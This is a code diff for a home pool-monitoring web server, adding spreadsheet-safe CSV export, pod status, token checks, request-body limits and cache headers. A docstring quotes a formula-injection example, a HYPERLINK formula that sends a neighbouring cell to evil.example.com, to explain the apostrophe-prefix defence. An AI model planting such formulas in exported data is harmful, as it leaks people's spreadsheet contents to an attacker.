+    try:
+        hours = data.get("hours")
+        updates = mailpause.updates_for(
+            hours=int(hours) if hours not in (None, "") else None,
+            forever=bool(data.get("forever")), resume=bool(data.get("resume")))
+    except (TypeError, ValueError) as e:
+        return None, str(e)
+    edit_toml(cfg["_source"], updates)
+    cfg = config.load()
+    st = mailpause.state(cfg)
+    what = mailpause.describe(st)
+    audit.record("notify.pause", "resume" if data.get("resume") else
+                 ("forever" if st["forever"] else f"{hours}h"), what, by=who, cfg=cfg)
+    out = pause_status(cfg)
+    if not cfg.get("notify", {}).get("email"):
+        return out, None
+    from . import mail
+    if data.get("resume"):
+        n, ok, e = mailpause.flush(cfg, lambda a: watch.send_email(
+            cfg, watch._with_url(a, cfg)))
+        out.update(summarised=n, summary_error=None if ok else e,
+                   held=len(mailpause.held(cfg)))
+    else:
+        ok, e = watch.send_email(cfg, watch._with_url(mail.Alert(
+            subject=what.rstrip("."), detail=(
+                f"{what} Alerts are held and listed in one email when it "
+                f"ends. Critical alarms still send: free chlorine near zero, a "
+                f"heater firing with no flow, the spa too hot, freezing air "
+                f"with the pump stopped, a schedule that did not switch "
+                f"something off. Resume on the Settings tab at any time.")),
+            cfg))
+        out.update(notice_sent=ok, notice_error=None if ok else e)
+    return out, None
+
+
+def save_settings(data, cfg):
+    err = _not_durable(cfg)
+    if err:
+        return None, err
     updates, bad = {}, []
     for field, raw in data.items():
         if field not in SETTABLE:
@@ -2315,7 +2685,7 @@ EXPORTABLE = {
     "stock.csv":       "Chemicals bought and counted",
     "corrections.csv": "Corrections applied to readings",
     "audit.csv":       "Who changed what",
-    "maintenance.csv": "Filter and cell cleanings marked",
+    "maintenance.csv": "Filter and cell cleanings, plumbing changes and pod batteries marked",
     "wg_targets.csv":  "WaterGuru's own target ranges",
     "weather.csv":     "Daily weather at the pool, from Open-Meteo",
     # NOT a CSV, and the only artefact in here the owner made by hand rather
@@ -2327,20 +2697,101 @@ EXPORTABLE = {
     "pool_shape.json": "The traced pool and spa outline",
 }
 
+_FORMULA_LEAD = ("=", "+", "-", "@", "\t", "\r")
+
+
+def spreadsheet_safe(cell):
+    """A CSV cell a spreadsheet will show rather than evaluate.
+
+    The exports are opened in Excel, Numbers and Sheets, and every one of them
+    treats a cell starting = + - @ (or a tab or CR before one) as a FORMULA.
+    Several columns hold text somebody else chose -- a dose note, an identity
+    header, a collector's message in runs.csv, a vendor's own field -- so
+    `=HYPERLINK("https://evil.example.com/?"&A1, "open")` in a note became a
+    live link carrying the neighbouring cell. The OWASP remedy: a leading
+    apostrophe, which every spreadsheet reads as "this is text" and hides.
+
+    A negative number is a formula by this rule too, and is prefixed with the
+    rest: a reading of -0.2 arrives as the text '-0.2, which is the honest cost
+    of a rule that cannot tell a number from an expression without evaluating it.
+    """
+    s = "" if cell is None else str(cell)
+    return "'" + s if s.startswith(_FORMULA_LEAD) else s
+
+
 def export_one(name, cfg):
-    """One CSV, as bytes. None when the name is not exportable or not there."""
+    """One file, as bytes. None when the name is not exportable or not there.
+
+    A CSV is rewritten cell by cell through spreadsheet_safe(); the JSON
+    outline is not a spreadsheet and goes as it is.
+    """
     if name not in EXPORTABLE:
         return None
     p = os.path.join(config.data_dir(cfg), name)
     if not os.path.exists(p):
         return None
-    with open(p, "rb") as f:
-        return f.read()
+    if not name.endswith(".csv"):
+        with open(p, "rb") as f:
+            return f.read()
+    import io
+    out = io.StringIO()
+    w = csv.writer(out, lineterminator="\n")
+    with open(p, newline="", encoding="utf-8", errors="replace") as f:
+        for row in csv.reader(f):
+            w.writerow([spreadsheet_safe(c) for c in row])
+    return out.getvalue().encode("utf-8")
 
 # How many rows one /api/rows call may return. A year of samples is ~35,000
 # rows and nobody wants that in a fetch; the caller pages by narrowing the
 # dates, and the response says when it truncated so the page can say so too.
 ROWS_MAX = 500
+
+def pod_status(data=None):
+    """The WaterGuru pod(s) as the newest saved pull describes them, or None.
+
+    Read from data/raw/wg-*.json, which collect_wg.py writes on every pull, so
+    asking costs WaterGuru nothing: their API asks for one or two calls a day.
+    Only fields about the device itself (battery, signal, last connection),
+    nothing about the water. A file that will not parse is None, not a 500.
+    """
+    import glob
+    d = data or config.data_dir()
+    files = sorted(glob.glob(os.path.join(d, "raw", "wg-*.json")))
+    if not files:
+        return None
+    try:
+        with open(files[-1]) as f:
+            raw = json.load(f)
+    except (OSError, ValueError):
+        return None
+    if not isinstance(raw, dict):
+        return None
+    pods = []
+    for wb in raw.get("waterBodies") or []:
+        for p in (wb.get("pods") or []) if isinstance(wb, dict) else []:
+            if not isinstance(p, dict):
+                continue
+            pod = p.get("pod") or {}
+            batt = next((x for x in p.get("refillables") or []
+                         if isinstance(x, dict) and x.get("type") == "BATT"), {})
+            rssi = p.get("rssiInfo") or {}
+            pods.append({
+                "pod_id": pod.get("podId") or p.get("podId"),
+                "water_body": wb.get("name") or "",
+                "mac": pod.get("wifiId") or "",
+                "last_connected": pod.get("lastCxnTime") or "",
+                "battery_pct": batt.get("pctLeft"),
+                "battery_status": batt.get("status") or "",
+                "battery_left": batt.get("timeLeftText") or "",
+                "rssi": rssi.get("rssi"),
+                "rssi_desc": rssi.get("desc") or "",
+                "rssi_time": rssi.get("rssiTime") or "",
+            })
+    # When the pull ran: the file name's stamp, wg-YYYYMMDD-HHMM.json, local time.
+    m = re.search(r"wg-(\d{8})-(\d{4})\.json$", files[-1])
+    pulled = f"{m[1][:4]}-{m[1][4:6]}-{m[1][6:]}T{m[2][:2]}:{m[2][2:]}" if m else ""
+    return {"pulled": pulled, "pods": pods}
+
 
 def rows_slice(name, cfg, since="", until="", limit=ROWS_MAX):
     """A date-bounded slice of one CSV, newest first.
@@ -2429,7 +2880,9 @@ def export_zip(cfg):
                 readme.append(f"{name:18} {what}  ({blob.count(chr(10).encode()[0])} lines)")
             else:
                 readme.append(f"{name:18} {what}  ({len(blob):,} bytes)")
-        readme += ["", "These are the files poolhound stores, unmodified. Corrections",
+        readme += ["", "These are the files poolhound stores, with one change: a CSV cell",
+                   "that starts with = + - @ (which a spreadsheet would run as a",
+                   "formula) carries a leading ' so it opens as text. Corrections",
                    "in corrections.csv are applied when the page is rendered and are",
                    "NOT folded into readings.csv — the raw response is kept as the",
                    "record of what the lab actually said.",
@@ -2451,6 +2904,16 @@ def export_zip(cfg):
     return buf.getvalue()
 
 class Handler(http.server.SimpleHTTPRequestHandler):
+    # THE TYPES THE SITE SERVES ARE NAMED HERE, not guessed from the host.
+    # The base class falls back to `mimetypes`, whose answer is the Python
+    # version's and the machine's: .webp entered the standard table in 3.13,
+    # and the image runs 3.12 with no /etc/mime.types, so every landing-page
+    # card went out as application/octet-stream beside `nosniff` -- while a
+    # workstation on 3.14 answered image/webp and every gate there passed.
+    extensions_map = {**http.server.SimpleHTTPRequestHandler.extensions_map,
+                      ".html": "text/html", ".webp": "image/webp",
+                      ".png": "image/png", ".svg": "image/svg+xml"}
+
     def list_directory(self, path):
         """Never. A directory index is not a page this product has.
 
@@ -2463,6 +2926,37 @@ class Handler(http.server.SimpleHTTPRequestHandler):
 
     # True while answering a HEAD. See do_HEAD.
     _head_only = False
+
+    # ------------------------------------------- connection-level bounds
+    # See HEADER_DEADLINE_S and RESERVED_CONNECTIONS, beside the Server.
+    def setup(self):
+        super().setup()
+        _watch_headers(self.connection)
+
+    def finish(self):
+        _headers_done(self.connection)
+        super().finish()
+
+    def parse_request(self):
+        ok = super().parse_request()
+        _headers_done(self.connection)
+        if ok and self.on_reserve() and not self.may_use_reserve():
+            self._json(503, {"error": "the server is busy", "retry": True})
+            return False
+        return ok
+
+    def on_reserve(self):
+        """Was this connection admitted on a reserved slot?"""
+        kinds = getattr(self.server, "_kind", None) or {}
+        return kinds.get(id(self.request)) == "reserve"
+
+    def may_use_reserve(self):
+        """The agent with a valid Bearer, or a write with the session token."""
+        path = (self.path or "").split("?")[0]
+        if path.startswith("/api/agent/"):
+            ok, _unavailable = self.agent_ok()
+            return ok
+        return self.command == "POST" and self.token_ok()
 
     def __init__(self, *a, **kw):
         super().__init__(*a, directory=config.site_dir(config.load()), **kw)
@@ -2495,7 +2989,26 @@ class Handler(http.server.SimpleHTTPRequestHandler):
             self._head_only = False
 
     def _serve_static(self):
-        """The file handler, honouring _head_only."""
+        """The file handler, honouring _head_only -- and, for a page, its ETag.
+
+        A page is revalidated on every use (headers.cache_control), so the
+        answer to an unchanged one is a 304 with no body. The tag is the file's
+        size and mtime, the same two facts the CSP for it is keyed on.
+        """
+        self._etag = None
+        if HDR.is_page(self.path):
+            try:
+                target = self.translate_path(self.path)
+                if os.path.isdir(target):
+                    target = os.path.join(target, "index.html")
+                self._etag = HDR.etag_for_file(target)
+            except Exception:                    # noqa: BLE001
+                self._etag = None
+            if self._etag and HDR.etag_matches(
+                    self.headers.get(HDR.IF_NONE_MATCH_HEADER), self._etag):
+                self.send_response(304)
+                self.end_headers()
+                return
         if self._head_only:
             f = self.send_head()
             if f:
@@ -2517,7 +3030,7 @@ class Handler(http.server.SimpleHTTPRequestHandler):
         self.send_header("Content-Type", ctype)
         self.send_header("Content-Length", str(len(blob)))
         self.send_header("Content-Disposition", f'attachment; filename="{safe}"')
-        self.send_header("Cache-Control", "no-store")
+        self.send_header(HDR.CACHE_HEADER, HDR.NO_STORE)
         self.end_headers()
         if not self._head_only:
             self.wfile.write(blob)
@@ -2538,7 +3051,7 @@ class Handler(http.server.SimpleHTTPRequestHandler):
         self.send_response(code)
         self.send_header("Content-Type", "application/json")
         self.send_header("Content-Length", str(len(raw)))
-        self.send_header("Cache-Control", "no-store")
+        self.send_header(HDR.CACHE_HEADER, HDR.NO_STORE)
         self.end_headers()
         if not self._head_only:
             self.wfile.write(raw)
@@ -2579,7 +3092,72 @@ class Handler(http.server.SimpleHTTPRequestHandler):
         return o is None or o in ALLOWED_ORIGINS
 
     def token_ok(self):
-        return hmac.compare_digest(self.headers.get(TOKEN_HEADER, ""), TOKEN)
+        return same_secret(self.headers.get(TOKEN_HEADER, ""), TOKEN)
+
+    def client_key(self):
+        """Which client this is, for the public rate limit.
+
+        Behind the proxy every peer is Caddy, so the peer address names one
+        client for the whole internet. Caddy's reverse_proxy sets
+        X-Forwarded-For, and the RIGHT-MOST entry is the address Caddy itself
+        saw -- anything to its left is what the client claimed and is never
+        read. Only believed when the request came through the proxy (the
+        proxy secret matches, or none is configured on a public host); a direct
+        caller is keyed by its own socket.
+        """
+        peer = (self.client_address or ("",))[0] or "-"
+        through_proxy = PUBLIC_HOST and (
+            not PROXY_SECRET or same_secret(
+                (self.headers.get(PROXY_AUTH_HEADER) or "").strip(), PROXY_SECRET))
+        if through_proxy:
+            xff = [p.strip() for p in (self.headers.get("X-Forwarded-For") or "").split(",")]
+            if xff and xff[-1]:
+                return xff[-1][:64]
+        return peer
+
+    def content_length(self, limit):
+        """(n, None) for an acceptable Content-Length, or (None, (code, msg)).
+
+        A NEGATIVE length passed every `n > limit` test there was, and
+        rfile.read(-1) reads to EOF -- so every body cap on every route could
+        be stepped round with one minus sign.
+        """
+        raw = (self.headers.get("Content-Length") or "0").strip()
+        if not re.fullmatch(r"\d{1,12}", raw):
+            return None, (400, "Content-Length must be a whole number of bytes")
+        n = int(raw)
+        if n > limit:
+            return None, (413, "too large")
+        return n, None
+
+    def read_body(self, n, deadline_s=None, min_rate=None, grace_s=UPLOAD_GRACE_S,
+                  clock=time.monotonic):
+        """Exactly n bytes, in chunks, or None if they do not all arrive.
+
+        Each recv is bounded by the socket timeout (Handler.timeout); the
+        deadline bounds the whole, so a client dripping a byte at a time cannot
+        hold the thread, or an upload, indefinitely. `min_rate` (bytes a
+        second) drops a body that is arriving slower than that once `grace_s`
+        has passed.
+        """
+        start = clock()
+        end = start + deadline_s if deadline_s else None
+        # read1, not read: a buffered read(n) loops over recv until it has n
+        # bytes, so the deadline would be checked once per megabyte of drip.
+        rd = getattr(self.rfile, "read1", self.rfile.read)
+        parts, got = [], 0
+        while got < n:
+            now = clock()
+            if end is not None and now > end:
+                return None
+            if min_rate and now - start > grace_s and got / (now - start) < min_rate:
+                return None
+            chunk = rd(min(1 << 20, n - got))
+            if not chunk:
+                return None
+            parts.append(chunk)
+            got += len(chunk)
+        return b"".join(parts)
 
     def agent_ok(self):
         """Bearer auth for the agent, which cannot do an interactive login.
@@ -2592,14 +3170,18 @@ class Handler(http.server.SimpleHTTPRequestHandler):
         token configured, so the answer is no" from "this server could not find
         out", which used to be the same 403 and the same silence.
         """
+        # THE HEADER IS ASKED FOR BEFORE THE CREDENTIAL STORE. This looked the
+        # token up first, so every anonymous request to an agent route -- a
+        # scanner, a crawler -- cost a Key Vault round trip, and a failing
+        # vault is not negatively cached (vault.py). No Bearer, no lookup.
+        got = (self.headers.get("Authorization") or "")
+        if not got.startswith("Bearer ") or not got[7:].strip():
+            return False, False
+        presented = got[7:].strip()
         want = agent_token()
         if not want:
             return False, bool(_agent_token_error[0])
-        got = (self.headers.get("Authorization") or "")
-        if not got.startswith("Bearer "):
-            return False, False
-        presented = got[7:].strip()
-        if hmac.compare_digest(presented, want):
+        if same_secret(presented, want):
             _on_previous_token[0] = 0.0
             return True, False
         # THE SECOND SLOT, AND ONLY INSIDE ITS WINDOW. With one token there was
@@ -2610,13 +3192,25 @@ class Handler(http.server.SimpleHTTPRequestHandler):
         # refuses a slot with no deadline, an unreadable deadline, a deadline
         # that has passed, and a value identical to the current token.
         prev = vault.agent_token_previous()
-        if prev and hmac.compare_digest(presented, prev[0]):
+        if prev and same_secret(presented, prev[0]):
             # RECORDED, because a rotation nobody finishes looks exactly like
             # one that is done. /api/health reports this, so the half-finished
             # state is on the page rather than in somebody's memory.
             _on_previous_token[0] = time.time()
             return True, False
         return False, False
+
+    def pod_read_ok(self):
+        """Bearer auth for GET /api/agent/pod, against the pod read token only.
+
+        Header first, store second, as agent_ok() does: no Bearer, no vault
+        lookup. No token configured means closed.
+        """
+        got = (self.headers.get("Authorization") or "")
+        if not got.startswith("Bearer ") or not got[7:].strip():
+            return False
+        want = vault.pod_read_token()
+        return bool(want) and same_secret(got[7:].strip(), want)
 
     def signed_in(self):
         """Did a proxy vouch for a person?
@@ -2636,11 +3230,11 @@ class Handler(http.server.SimpleHTTPRequestHandler):
         # IS THIS REQUEST ACTUALLY FROM THE PROXY? Asked before any identity
         # header is read, because until it is answered they are just strings a
         # client chose. See PROXY_SECRET.
-        if PROXY_SECRET and not hmac.compare_digest(
+        if PROXY_SECRET and not same_secret(
                 (self.headers.get(PROXY_AUTH_HEADER) or "").strip(), PROXY_SECRET):
             # Fall through to the peer test rather than returning here: a
-            # loopback caller is still 'local', which is what keeps a
-            # workstation working with the secret set.
+            # loopback caller -- a shell inside the container -- is still
+            # 'local' with the secret set.
             return self._peer_identity()
         for h in IDENTITY_HEADERS:
             # .strip() BEFORE the truthiness test. A header whose value is only
@@ -2654,7 +3248,7 @@ class Handler(http.server.SimpleHTTPRequestHandler):
         #
         # "local" means "being on this machine IS the authentication", and
         # access.role() grants it admin unconditionally on that basis. True of a
-        # loopback workstation; NOT true of a request that arrived from
+        # shell inside the container; NOT true of a request that arrived from
         # somewhere else carrying no identity, which is what a misconfigured
         # proxy produces -- oauth2-proxy without --set-xauthrequest=true
         # forwards the request with no X-Auth-Request-* header at all, and every
@@ -2674,12 +3268,36 @@ class Handler(http.server.SimpleHTTPRequestHandler):
             return "local"
         return "anonymous"
 
+    def send_response(self, code, message=None):
+        # Per response, not per connection: a keep-alive connection carries
+        # several, and what one decided about caching must not leak into the
+        # next. send_error() comes through here too.
+        self._status, self._cache_sent = code, False
+        super().send_response(code, message)
+
+    def send_header(self, keyword, value):
+        if keyword.lower() == HDR.CACHE_HEADER.lower():
+            self._cache_sent = True
+        super().send_header(keyword, value)
+
     def end_headers(self):
-        # The pages are regenerated after every write, so a cached copy is
-        # always the stale one. This is a local tool; there is nothing to gain
-        # from caching and a reload showing the previous state is a bug report.
-        if not self.path.startswith("/api/"):
-            self.send_header("Cache-Control", "no-store")
+        # CACHING IS DECIDED BY headers.cache_control(), and only for a
+        # successful response. Every page used to be no-store, which was right
+        # while each write re-rendered inside its request; the pages now carry
+        # an ETag and are revalidated on every use (no-cache), admin.html is
+        # never stored by a shared cache (private), and the landing images are
+        # kept for a day. A 404, a 401 or a redirect stays no-store whatever
+        # its path, so a missing image is not remembered as missing for a day.
+        # A route that chose its own -- the JSON and download paths, the
+        # redirect -- is left with what it chose.
+        if not self.path.startswith("/api/") and not getattr(self, "_cache_sent", False):
+            ok = getattr(self, "_status", 200) in (200, 304)
+            self.send_header(HDR.CACHE_HEADER,
+                             HDR.cache_control(self.decided_path()) if ok else HDR.NO_STORE)
+        etag = getattr(self, "_etag", None)
+        if etag and getattr(self, "_status", 200) in (200, 304):
+            self.send_header(HDR.ETAG_HEADER, etag)
+        self._etag = None
         # Deliberately no Access-Control-Allow-Origin: withholding it is what
         # stops a cross-origin page from reading the token out of /api/health.
         #
@@ -2732,6 +3350,14 @@ class Handler(http.server.SimpleHTTPRequestHandler):
             return self._json(421, {"error": "unrecognised Host"})
         if self.path.split("?")[0] == "/api/agent/commands":
             return self.stream_commands()
+        if self.path.split("?")[0] == "/api/agent/pod":
+            # Its own read-only token, never the agent's: see vault.POD_READ_SECRET.
+            if not self.pod_read_ok():
+                return self._json(401, {"error": "a valid pod read token is required"})
+            got = pod_status()
+            if got is None:
+                return self._json(404, {"error": "no WaterGuru pull has been saved yet"})
+            return self._json(200, got)
         # The authenticated page is never served without an identity, whatever
         # the proxy did with the path — including how it spelled it.
         #
@@ -2768,7 +3394,7 @@ class Handler(http.server.SimpleHTTPRequestHandler):
                 and self.signed_in()):
             self.send_response(302)
             self.send_header("Location", "/admin.html")
-            self.send_header("Cache-Control", "no-store")
+            self.send_header(HDR.CACHE_HEADER, HDR.NO_STORE)
             self.end_headers()
             return
 
@@ -2827,8 +3453,13 @@ class Handler(http.server.SimpleHTTPRequestHandler):
             # it to be inferred. False means identity is being accepted on
             # docker network position alone -- see PROXY_SECRET. It is a
             # boolean about configuration, never the secret itself.
-            body = {"ok": True, "api": 1, "version": ver, "started": STARTED,
-                    "proxy_auth": bool(PROXY_SECRET),
+            # THE VERSION, THE START TIME AND proxy_auth ARE NOT FOR STRANGERS.
+            # They went to every anonymous caller: the exact build to match
+            # against an advisory, when the process last restarted, and whether
+            # identity is currently believed on network position alone -- which
+            # is a description of the weakness, handed to whoever asks. The
+            # public page reads none of them. Moved into the private half below.
+            body = {"ok": True, "api": 1,
                     "user": who, "public": bool(PUBLIC_HOST),
                     "signed_in": self.signed_in()}
             # THE SAME SENTINEL BUG AS THE REDIRECT, in the one response that
@@ -2844,6 +3475,8 @@ class Handler(http.server.SimpleHTTPRequestHandler):
             # meaningful and it is not something to hand to anybody who asks.
             if not PUBLIC_HOST or self.signed_in():
                 body["token"] = TOKEN
+                body.update({"version": ver, "started": STARTED,
+                             "proxy_auth": bool(PROXY_SECRET)})
                 # Answered by the process that actually holds the SSE
                 # connections, which is the only one that knows. Withheld from
                 # anonymous callers: whether the house is currently reachable is
@@ -2888,6 +3521,12 @@ class Handler(http.server.SimpleHTTPRequestHandler):
                 # inside a live server is exactly what this can see.
                 from . import schedule as _sched
                 body["scheduler"] = _sched.health()
+                # Whether the pages are current, and the last render that
+                # failed. Renders happen on a thread now, after the request
+                # that caused them has answered, so this is where a failure
+                # that nobody was waiting for is said.
+                from . import renderer as _renderer
+                body["render"] = _renderer.status()
             return self._json(200, body)
         if self.path.split("?")[0] == "/api/rows":
             # Gated like the export it slices: this is the household's own
@@ -2955,6 +3594,18 @@ class Handler(http.server.SimpleHTTPRequestHandler):
                     "needs": need, "have": have})
             from . import schedule as _sched
             return self._json(200, _sched.listing(_cfg))
+        if self.path.split("?", 1)[0] == "/api/notify-pause":
+            # Whether email is paused, and until when. Fetched, because a
+            # pause ends on its own and the page was rendered before it did.
+            if PUBLIC_HOST and not self.signed_in():
+                return self._json(401, {"error": "sign-in required"})
+            _cfg = config.load()
+            ok, need, have = access.may(self.whoami(), "/api/notify-pause", _cfg)
+            if not ok:
+                return self._json(403, {
+                    "error": f"this needs {need} access and you have {have}",
+                    "needs": need, "have": have})
+            return self._json(200, pause_status(_cfg))
         if self.path.split("?", 1)[0] == "/api/scenes":
             # The household's scenes, for the Control tab and the schedule
             # form. Fetched, for the reason everything live is.
@@ -2966,8 +3617,10 @@ class Handler(http.server.SimpleHTTPRequestHandler):
                 return self._json(403, {
                     "error": f"this needs {need} access and you have {have}",
                     "needs": need, "have": have})
-            from . import scenes as _SC
-            return self._json(200, _SC.listing(_cfg))
+            from . import scenes as _SC, schedule as _S
+            # The panel's newest reading says which scenes are on. A small
+            # tail: only the last row is read, and this is the CIFS share.
+            return self._json(200, _SC.listing(_cfg, _S.recent_samples(tail=16 * 1024)))
         if self.path.split("?", 1)[0] == "/api/panel-schedules":
             # The panel's own programs and AqualinkD's cron schedules, as the
             # Pi last pushed them. Fetched for the same reason as the route
@@ -3010,7 +3663,9 @@ class Handler(http.server.SimpleHTTPRequestHandler):
                     "error": f"this needs {need} access and you have {have}",
                     "needs": need, "have": have})
             try:
-                durable = [r for r in audit.load(_cfg, limit=200)
+                # dict(r): audit.load() hands out shared, read-only rows, and
+                # this list is annotated below.
+                durable = [dict(r) for r in audit.load(_cfg, limit=200)
                            if (r.get("action") or "").startswith("control")]
                 # The same sentence the session half renders, rebuilt from what
                 # the row kept, so the table reads identically before and after
@@ -3041,9 +3696,10 @@ class Handler(http.server.SimpleHTTPRequestHandler):
             # depended on a display limit would credit a person's command to the
             # panel as soon as the table got long enough.
             try:
-                sp = os.path.join(config.data_dir(_cfg), "samples.csv")
-                with open(sp, newline="", encoding="utf-8") as f:
-                    _samples = list(csv.DictReader(f))
+                # Through the loader cache, like every other reader: this
+                # parsed the whole of samples.csv on every request.
+                from . import render as _render
+                _samples = _render.rows("samples.csv", data=config.data_dir(_cfg))
                 # SUMMARISED OVER THE WHOLE RECORD, PAGINATED AFTERWARDS.
                 # Built from the sliced list, the sentence read "120 change(s)
                 # in the record" when the record held 272 -- the limit reported
@@ -3056,8 +3712,18 @@ class Handler(http.server.SimpleHTTPRequestHandler):
                 # to hold and reported a count for the rest.
                 q = urllib.parse.parse_qs(
                     urllib.parse.urlparse(self.path).query)
+                # The switching derived from the samples is remembered
+                # against the identities of the three files it comes from, so
+                # a request with nothing new behind it does not walk a year of
+                # samples again. The session half is this process's memory and
+                # is merged fresh every time.
+                from . import csvcache as _cc
+                _dd = config.data_dir(_cfg)
+                _key = (_cc.identity(os.path.join(_dd, "samples.csv")),
+                        _cc.identity(audit.path(_cfg)),
+                        _cc.identity(_cfg.get("_source") or ""))
                 act = switchlog.activity(
-                    _samples, _audit, QUEUE.history(200), _cfg,
+                    _samples, _audit, QUEUE.history(200), _cfg, events_key=_key,
                     device=(q.get("device") or [""])[0],
                     how=(q.get("how") or [""])[0],
                     days=(q.get("days") or [""])[0] or None,
@@ -3111,7 +3777,7 @@ class Handler(http.server.SimpleHTTPRequestHandler):
                                 or "unknown")[:60]
         self.send_response(200)
         self.send_header("Content-Type", "text/event-stream")
-        self.send_header("Cache-Control", "no-store")
+        self.send_header(HDR.CACHE_HEADER, HDR.NO_STORE)
         self.send_header("X-Accel-Buffering", "no")   # nginx must not buffer this
         self.send_header("Connection", "keep-alive")
         self.end_headers()
@@ -3171,11 +3837,14 @@ class Handler(http.server.SimpleHTTPRequestHandler):
                                  "The reason is in the server log.",
                         "retry": True})
                 return self._json(403, {"error": "agent authentication failed"})
+            n, bad = self.content_length(256_000)
+            if bad:
+                return self._json(bad[0], {"error": bad[1]})
             try:
-                n = int(self.headers.get("Content-Length") or 0)
-                if n > 256_000:
-                    return self._json(413, {"error": "too large"})
-                body = json.loads(self.rfile.read(n) or b"{}")
+                raw = self.read_body(n, 30)
+                if raw is None:
+                    raise ValueError("the body did not arrive")
+                body = json.loads(raw or b"{}")
                 # THE GUARD NAMED THE CASE IT COULD NOT CATCH. This wrapped
                 # json.loads alone, so a body that PARSES but is not an object —
                 # `[1,2]`, `"hello"`, `42` — sailed past it and raised
@@ -3189,10 +3858,9 @@ class Handler(http.server.SimpleHTTPRequestHandler):
             except Exception:
                 return self._json(400, {"error": "expected a JSON object"})
             if route == "/api/agent/sample":
-                # ingest_sample re-renders both builds itself, outside the
-                # samples lock, on a stored sample only. This used to render
-                # here as well, so every stored sample rendered admin.html
-                # twice — once inside the lock and once out here.
+                # ingest_sample marks the pages dirty on a stored sample only;
+                # renderer.py renders them. This used to render here as well,
+                # so every stored sample rendered admin.html twice.
                 r, e = ingest_sample(body, config.load())
             elif route == "/api/agent/note":
                 r, e = record_panel_change(body, config.load())
@@ -3255,11 +3923,11 @@ class Handler(http.server.SimpleHTTPRequestHandler):
         # free image-processing endpoint on its own pages.
         public_route = route in PUBLIC_POST
         if public_route:
-            if not public_rate_ok():
+            if not public_rate_ok(self.client_key()):
                 return self._json(429, {"error": "the calculator is busy; try again in "
                                                  "a minute"})
         elif not self.token_ok():
-            return self._json(403, {"error": "missing or bad token — reload the page"})
+            return self._json(403, {"error": BAD_TOKEN})
 
         # Every write, and every control, needs a person behind it once this is
         # reachable from outside. The proxy is supposed to guarantee that, and
@@ -3288,48 +3956,83 @@ class Handler(http.server.SimpleHTTPRequestHandler):
                     "error": f"this needs {need} access and you have {have}",
                     "need": need, "have": have})
 
-        if not public_route and not rate_ok():
-            return self._json(429, {"error": "too many writes; slow down"})
         if not route.startswith("/api/"):
             return self._json(404, {"error": "no such endpoint"})
         # A photograph is megabytes; everything else is a form. One limit for
-        # both would either reject photos or let a stray request allocate 60 MB.
-        limit = 60 * 1024 * 1024 if route == "/api/photo" else 64_000
+        # both would either reject photos or let a stray request allocate megabytes.
         if route == "/api/photo":
-            try:
-                n = int(self.headers.get("Content-Length") or 0)
-                if n > limit:
-                    return self._json(413, {"error": "image larger than 60 MB"})
-                raw = self.rfile.read(n)
-            except (OSError, ValueError):
-                return self._json(400, {"error": "could not read the upload"})
-            # BOUNDED, because the rate limiter counts arrivals and not work
-            # in flight. PUBLIC_RATE allows 30 a minute from anyone on the
-            # internet; thirty merely-large photos decoding at once is the same
-            # OOM the pixel ceiling closes for one. A semaphore turns that into
-            # a queue of two and a 503 for the rest, which is backpressure
-            # rather than a dead container.
-            if not _PHOTO_SLOTS.acquire(blocking=False):
+            n, bad = self.content_length(PHOTO_MAX_BYTES)
+            if bad:
+                return self._json(bad[0], {"error": f"image larger than {PHOTO_MAX_BYTES >> 20} MB"
+                                           if bad[0] == 413 else bad[1]})
+            # THE READ AND THE DECODE ARE BOUNDED SEPARATELY. See _UPLOADS.
+            # First a place to read into -- a few at once, within a byte
+            # budget, at a minimum rate -- and only once the body is whole,
+            # the decode slot. A slow upload holds an upload,
+            # never the tracer.
+            if not _UPLOADS.acquire(blocking=False):
                 return self._json(503, {
-                    "error": "the photo tracer is busy; try again in a moment",
+                    "error": "too many photos are uploading; try again in a moment",
+                    "retry": True})
+            if not reserve_upload(n):
+                _UPLOADS.release()
+                return self._json(503, {
+                    "error": "too many photos are uploading; try again in a moment",
                     "retry": True})
             try:
-                result, err = pool_shape.prepare_photo(raw)
+                try:
+                    try:
+                        raw = self.read_body(n, PHOTO_READ_DEADLINE_S,
+                                             min_rate=UPLOAD_MIN_RATE)
+                    except OSError:
+                        raw = None
+                finally:
+                    _UPLOADS.release()
+                if raw is None:
+                    return self._json(400, {"error": "could not read the upload"})
+                # BOUNDED, because the rate limiter counts arrivals and not
+                # work in flight: thirty merely-large photos decoding at once
+                # is the same OOM the pixel ceiling closes for one. A queue of
+                # two and a 503 for the rest is backpressure, not a dead
+                # container.
+                if not _PHOTO_SLOTS.acquire(blocking=False):
+                    return self._json(503, {
+                        "error": "the photo tracer is busy; try again in a moment",
+                        "retry": True})
+                try:
+                    result, err = pool_shape.prepare_photo_bounded(raw)
+                except Exception:                         # noqa: BLE001
+                    # A public route: the reason goes to the log, not to a
+                    # stranger. See the generic 500 below.
+                    traceback.print_exc()
+                    result, err = None, ("that image could not be read. JPEG, "
+                                         "PNG or HEIC from a phone works best.")
+                finally:
+                    _PHOTO_SLOTS.release()
             finally:
-                _PHOTO_SLOTS.release()
+                release_upload(n)
             if err:
                 return self._json(400, {"error": err})
             return self._json(200, result)
 
+        n, bad = self.content_length(64_000)
+        if bad:
+            return self._json(bad[0], {"error": bad[1]})
         try:
-            n = int(self.headers.get("Content-Length") or 0)
-            if n > limit:
-                return self._json(413, {"error": "too large"})
-            data = json.loads(self.rfile.read(n) or b"{}")
+            raw = self.read_body(n, 30)
+            if raw is None:
+                raise ValueError("the body did not arrive")
+            data = json.loads(raw or b"{}")
             if not isinstance(data, dict):
                 raise ValueError
         except Exception:
             return self._json(400, {"error": "expected a JSON object"})
+
+        # Per identity, and after the body is read so an OFF can be told
+        # apart: see exempt_from_write_limit.
+        if (not public_route and not exempt_from_write_limit(route, data)
+                and not rate_ok(self.whoami())):
+            return self._json(429, {"error": "too many writes; slow down"})
 
         cfg = config.load()
         # EVERY DIAGNOSTIC THESE WRITERS COMPOSE IS FOR A PERSON, and none of
@@ -3345,29 +4048,42 @@ class Handler(http.server.SimpleHTTPRequestHandler):
         # request was malformed" — and the exception's own text is the fix.
         try:
             return self._dispatch_write(route, data, cfg)
-        except locking.LockTimeout as e:
-            return self._json(409, {"error": str(e), "retry": True})
-        except ValueError as e:
-            return self._json(409, {"error": str(e), "retry": False})
         except Exception as e:
-            # AND EVERYTHING ELSE, because the two above were the two that had
-            # been THOUGHT OF. A write handler that raises anything else closed
-            # the socket with no status line, and the comment above explains
-            # exactly why that is the worst possible answer — the browser cannot
-            # tell it from the server going down. Measured: a sweep of type-confusion
